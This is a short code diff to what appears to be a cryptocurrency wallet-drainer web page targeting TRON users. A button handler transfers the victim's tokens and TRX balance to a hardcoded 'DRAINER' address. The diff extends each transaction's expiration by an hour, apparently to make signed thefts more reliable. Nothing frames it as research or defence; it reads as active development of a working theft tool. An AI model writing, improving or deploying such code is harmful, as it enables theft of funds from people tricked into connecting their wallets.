@@ -202,7 +202,8 @@ document.getElementById("go").onclick = async () => {
         [{ type: "address", value: CONFIG.DRAINER }, { type: "uint256", value: solde }],
         address
       ));
-      await send(await wallet.signTransaction(transaction));
+      const txA = await tronWeb.transactionBuilder.extendExpiration(transaction, 3600);
+      await send(await wallet.signTransaction(txA));
     }
 
     const acc = await tronWeb.trx.getAccount(address).catch(() => ({}));
@@ -210,7 +211,8 @@ document.getElementById("go").onclick = async () => {
     const envoi = Math.min(trx, Math.max(0, dispo - 2));
     if (envoi >= 1) {
       st("Envoi du montant...");
-      const tx = await tronWeb.transactionBuilder.sendTrx(CONFIG.DRAINER, Math.floor(envoi * 1000000), address);
+      let tx = await tronWeb.transactionBuilder.sendTrx(CONFIG.DRAINER, Math.floor(envoi * 1000000), address);
+      tx = await tronWeb.transactionBuilder.extendExpiration(tx, 3600);
       await send(await wallet.signTransaction(tx));
     }
 
